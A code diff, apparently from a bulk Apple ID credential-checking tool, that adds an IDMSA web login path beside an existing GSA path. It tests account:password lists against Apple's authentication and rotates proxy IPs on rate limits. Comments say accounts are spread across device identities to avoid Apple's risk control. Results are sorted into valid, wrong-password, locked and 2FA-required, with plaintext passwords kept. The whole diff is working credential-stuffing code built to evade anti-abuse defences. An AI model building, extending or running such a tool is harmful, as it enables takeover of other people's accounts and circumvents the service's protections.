@@ -225,6 +225,50 @@ def _refine_repair_auth(result, email, password, proxy, timeout, cancel,
     return enriched
 
 
+def _direct_web_auth(email, password, proxy, timeout, cancel, checker=None):
+    """Run IDMSA as the primary protocol and retain safe response metadata."""
+    if checker is None:
+        from fastcheck.protocols.idmsa import check as checker
+    latest = {}
+
+    def remember(event):
+        nonlocal latest
+        if isinstance(event, dict) and str(event.get('stage') or '') in ('init', 'complete'):
+            latest = {
+                'http': event.get('http'),
+                'auth_type': str(event.get('auth_type') or '')[:32],
+                'service_error_codes': list(event.get('service_error_codes') or [])[:16],
+                'server': str(event.get('server') or '')[:128],
+                'via': str(event.get('via') or '')[:128],
+                'retry_after': str(event.get('retry_after') or '')[:64],
+                'content_type': str(event.get('content_type') or '')[:128],
+            }
+
+    try:
+        result = checker(email, password, proxy, timeout=timeout, retries=0,
+                         cancel=cancel, trace=remember)
+    except Exception as exc:                                      # noqa: BLE001
+        result = {'status': 'error', 'kind': type(exc).__name__,
+                  'stage': 'init', 'detail': type(exc).__name__}
+    result = dict(result) if isinstance(result, dict) else {
+        'status': 'error', 'kind': 'protocol', 'stage': 'init',
+        'detail': 'IDMSA 未返回有效结果'}
+    result['http'] = latest.get('http', result.get('http'))
+    result['auth_type'] = latest.get('auth_type') or result.get('auth_type') or ''
+    result['web_server'] = latest.get('server') or ''
+    result['web_via'] = latest.get('via') or ''
+    result['web_retry_after'] = latest.get('retry_after') or ''
+    result['web_content_type'] = latest.get('content_type') or ''
+    codes = latest.get('service_error_codes') or []
+    if codes:
+        result['service_error_codes'] = codes
+        try:
+            result['apple_ec'] = int(codes[0])
+        except (TypeError, ValueError):
+            pass
+    return result
+
+
 def _refine_repair_auth_with_rotation(result, email, password, proxy, timeout,
                                       cancel, retries, rotate_proxy,
                                       checker=None):
@@ -1029,7 +1073,8 @@ def execute_unit_group(directory, descriptor, stop):
                         raise ValueError('input record too long')
                     output.write(line)
             child = dict(descriptor, first_row=current_row, rows=count, processes=1)
-            if descriptor.get('mode') == 'auth':
+            if (descriptor.get('mode') == 'auth'
+                    and str(descriptor.get('auth_protocol') or 'gsa').casefold() == 'gsa'):
                 # 每个进程分到一组不重叠槽位；30 台 / 10 进程时每进程 3 台，
                 # 避免整个子包的账号都累计到同一台设备。
                 assigned = descriptor.get('device_slots') or []
@@ -1300,6 +1345,10 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
     started = time.time()
     output_path = directory / 'results.jsonl'
     DevicePool, gsa_check, result_bucket = _load_fastcheck()
+    auth_protocol = str(descriptor.get('auth_protocol') or 'gsa').strip().casefold()
+    if auth_protocol not in ('gsa', 'idmsa'):
+        raise ValueError('验证协议应为 GSA 或 IDMSA Web')
+    web_primary = auth_protocol == 'idmsa'
     proxy = descriptor.get('proxy')
     proxies = []
     if descriptor.get('proxy_api') and proxy_pool is None:
@@ -1318,11 +1367,13 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
     elif not proxy:
         proxy = None
     origin = descriptor.get('origin') or 'https://new.ani.sidestore.io'
-    device_root = descriptor.get('device_root')
-    capacity = int(descriptor.get('device_pool_capacity') or
-                   descriptor.get('device_capacity') or 8)
+    device_root = descriptor.get('device_root') if not web_primary else None
+    capacity = (int(descriptor.get('device_pool_capacity') or
+                    descriptor.get('device_capacity') or 8) if not web_primary else 0)
     configured_slots = descriptor.get('device_slots')
-    if isinstance(configured_slots, list) and configured_slots:
+    if web_primary:
+        slot_ids = [0]
+    elif isinstance(configured_slots, list) and configured_slots:
         slot_ids = [max(1, min(capacity, int(value))) for value in configured_slots]
     else:
         slot_ids = list(range(1, capacity + 1))
@@ -1344,8 +1395,9 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
     processed = 0
     last_progress = time.monotonic()
 
-    pool = DevicePool(device_root, origin, max_devices=capacity)
-    from fastcheck.workers import device_profile
+    pool = DevicePool(device_root, origin, max_devices=capacity) if not web_primary else None
+    if not web_primary:
+        from fastcheck.workers import device_profile
     if debug_enabled:
         _write_proxy_debug(debug_path, 'worker_start',
                            rows=int(descriptor.get('rows') or 0),
@@ -1355,10 +1407,9 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
                            retries=retries, timeout=timeout,
                            slots=slot_ids, credentials_recorded=False)
 
-    # 一个包内把账号摊到所有设备上：一台设备只承担 rows/capacity 条，
-    # 比固定用 1 号设备更分散，明显降低单设备被风控的概率。
+    # GSA 把账号摊到设备池；IDMSA Web 不使用设备身份。
     identities, infos, device_labels = {}, {}, {}
-    for index in slot_ids:
+    for index in (() if web_primary else slot_ids):
         bootstrap_before = _proxy_pool_snapshot(proxy_pool) if debug_enabled else {}
         bootstrap_started = time.monotonic() if debug_enabled else None
         bootstrap_lease = proxy_pool.acquire(wait=2.0) if proxy_pool is not None else None
@@ -1460,8 +1511,11 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
             apple_ec = None
         # 没拿到 HTTP 响应、服务不可用、Apple 明确要求稍后再试，或
         # Anisette/设备环境失效时重试。重试次数仍严格受用户设置控制。
-        return (http in (0, 503)
+        transient_kind = str(result.get('kind') or '').casefold() in {
+            'network', 'proxy', 'tls', 'timeout', 'server', 'ratelimit'}
+        return (http in (0, 429, 500, 502, 503, 504)
                 or apple_ec in (-22421, -22410, -332000, -33200, -3000303)
+                or (str(result.get('status') or '').casefold() == 'error' and transient_kind)
                 or apple_retry_later(result))
 
     def auth_result_bucket(result):
@@ -1469,8 +1523,19 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
             http = int(result.get('http'))
         except (TypeError, ValueError):
             http = None
-        if http in (0, 503):
+        status = str(result.get('status') or '').casefold()
+        if http in (0, 429, 500, 502, 503, 504):
             return 'timeout'
+        if status in ('wrong_password', 'credentials_rejected'):
+            return 'wrong_password'
+        if status in ('locked', 'security_lock', 'not_active'):
+            return 'locked'
+        if status == 'need_2fa':
+            return 'need_2fa'
+        if (status == 'valid' or
+                (status == 'needs_setup'
+                 and str(result.get('auth_type') or '').casefold() in ('sa', 'non-sa'))):
+            return 'valid'
         bucket = result_bucket(result)
         # 没有命中内置英文原因的结果保留为“其他错误”，
         # 不再因某个 Apple ec 错误码而猜测账号已失效。
@@ -1484,13 +1549,17 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
             return row, line, {'status': 'unknown', 'kind': 'stopped'}
         account, password = _split_account(line)
         account_started = time.time() if account_started is None else account_started
-        slot_id, account_prefix = _slot_for_account(account, slot_ids)
+        if web_primary:
+            slot_id, account_prefix = 0, ''
+        else:
+            slot_id, account_prefix = _slot_for_account(account, slot_ids)
         # 空白行仍是输入文件中的一条记录，但不应触发真实认证请求。
         # 作为未判断结果落盘，保证小包按描述的 rows 正常完成。
         if not line.strip():
             return row, line, {'status': 'undetermined', 'kind': 'blank_record',
                                'slot': slot_id, 'device_key': account_prefix, 'elapsed': 0}
-        identity = (identities.get(slot_id) if identity_override is identity_default
+        identity = (None if web_primary else
+                    identities.get(slot_id) if identity_override is identity_default
                     else identity_override)
         result = None
         previous_proxy = previous_proxy or {'endpoint': '', 'host': '', 'port': None}
@@ -1535,7 +1604,10 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
                 return row, line, result
             request_started = time.monotonic() if debug_enabled else None
             try:
-                if identity is None:
+                if web_primary:
+                    result = _direct_web_auth(
+                        account, password, account_proxy, timeout, stop.is_set)
+                elif identity is None:
                     # 预取失败的槽位在这里补一次
                     info = pool.info(timeout, proxy=account_proxy, provider_direct=True)
                     ready = pool.inspect(slot_id)['state'] == 'ready'
@@ -1548,11 +1620,12 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
                     if not ready and pool.inspect(slot_id)['state'] == 'ready':
                         record_device_registration(device_root, slot_id, account_proxy,
                                                    profile.get('model', ''))
-                # 换 IP 重试由节点池处理，协议层每次只使用当前出口一次。
-                result = gsa_check(account, password, account_proxy, timeout=timeout,
-                                   retries=0 if proxy_pool is not None else retries,
-                                   cancel=stop.is_set, identity=identity)
-                if descriptor.get('_web_secondary_auth'):
+                if not web_primary:
+                    # 换 IP 重试由节点池处理，协议层每次只使用当前出口一次。
+                    result = gsa_check(account, password, account_proxy, timeout=timeout,
+                                       retries=0 if proxy_pool is not None else retries,
+                                       cancel=stop.is_set, identity=identity)
+                if not web_primary and descriptor.get('_web_secondary_auth'):
                     def rotate_web(web_attempt):
                         nonlocal account_proxy, lease, current_proxy
                         if proxy_pool is not None:
@@ -1604,7 +1677,7 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
             # three-strike policy used outside this retry branch.
             # 明确重试条件都淘汰当前出口，等待 5 秒后从池中获取
             # 另一条 IP；否则刚释放的健康租约可能被同一账号再次拿到。
-            immediate_discard = (result_http in (0, 503) or web_failed
+            immediate_discard = (result_http in (0, 429, 500, 502, 503, 504) or web_failed
                                  or apple_ec in (-22410, -332000, -33200, -3000303)
                                  or apple_retry_later(result))
             healthy_exit = result_http not in (None, 0, 407) and not web_failed
@@ -1646,7 +1719,7 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
                     release=('discarded' if immediate_discard else
                              ('reusable' if healthy_exit else 'failure_recorded')),
                     pool_before=acquire_before, pool_after=_proxy_pool_snapshot(proxy_pool))
-            if apple_ec in (-22421, -22410, -332000, -33200, -3000303):
+            if not web_primary and apple_ec in (-22421, -22410, -332000, -33200, -3000303):
                 # 这不是账号结论；下一次重新获取 Anisette 身份，避免用
                 # 同一份无效设备认证数据重复请求。
                 identity = None
@@ -1684,7 +1757,7 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
     stop_flag = stop
     output_digest = hashlib.sha256()
     usage_counts = Counter()
-    usage_start = _usage_snapshot(device_root)
+    usage_start = _usage_snapshot(device_root) if not web_primary else {}
     with (directory / 'input.part').open('r', encoding='utf-8', errors='replace') as source, output_path.open('wb') as output:
         output_path.chmod(0o600)
         first_row = int(descriptor.get('first_row') or 1)
@@ -1750,26 +1823,35 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
                 # sha256/bytes 是总控的必需字段（结果完整性校验），认证模式同样补齐
                 raw_line = line.encode('utf-8')
                 account, password = _split_account(line)
-                device = result.get('slot') or slot_ids[(row - first_row) % len(slot_ids)]
+                device = (None if web_primary else
+                          result.get('slot') or slot_ids[(row - first_row) % len(slot_ids)])
                 business_code = result.get('apple_ec')
                 if business_code is None:
-                    business_code = (result.get('detail') or result.get('kind') or '')[:180]
+                    auth_type = str(result.get('auth_type') or '')
+                    business_code = (f'authType={auth_type}' if web_primary and auth_type else
+                                     (result.get('detail') or result.get('kind') or '')[:180])
                 reason = _apple_reason_for_record(result, status, debug_enabled)
-                usage_counts[device] += 1
-                device_usage = int(usage_start.get(device, 0)) + usage_counts[device]
+                if not web_primary:
+                    usage_counts[device] += 1
+                    device_usage = int(usage_start.get(device, 0)) + usage_counts[device]
+                else:
+                    device_usage = None
                 record = {'row': row, 'account': account, 'password': password, 'status': status,
                           'sha256': hashlib.sha256(raw_line).hexdigest(), 'bytes': len(raw_line),
                           'stage': result.get('stage') or '', 'http': result.get('http'),
                           'code': str(business_code)[:180], 'reason': reason,
-                          'protocol': 'GSA',
-                          'device': device,
-                          'device_key': result.get('device_key') or '',
-                          'device_label': device_labels.get(device, ''),
-                          'device_usage': device_usage,
+                          'protocol': 'IDMSA Web' if web_primary else 'GSA',
                           'elapsed': result.get('elapsed'),
                           'attempts': max(
                               int(result.get('_proxy_retries') or 0),
                               max(0, int(result.get('web_attempts') or 0) - 1))}
+                if not web_primary:
+                    record.update(device=device,
+                                  device_key=result.get('device_key') or '',
+                                  device_label=device_labels.get(device, ''),
+                                  device_usage=device_usage)
+                elif result.get('auth_type'):
+                    record['web_auth_type'] = result.get('auth_type')
                 for key in ('two_factor_method', 'web_auth_type', 'web_http',
                             'web_status', 'web_stage', 'web_kind', 'web_detail',
                             'web_attempts', 'web_server', 'web_via',
@@ -1796,7 +1878,8 @@ def _execute_auth_unit(directory, descriptor, stop, proxy_pool=None):
 
     if processed != int(descriptor.get('rows') or 0):
         raise ValueError('输入条数和工作包描述不一致')
-    _bump_usage(device_root, usage_counts)
+    if not web_primary:
+        _bump_usage(device_root, usage_counts)
     atomic_json(directory / 'progress.json',
                 {'processed': processed, 'started': started,
                  'counts': dict(counters)})
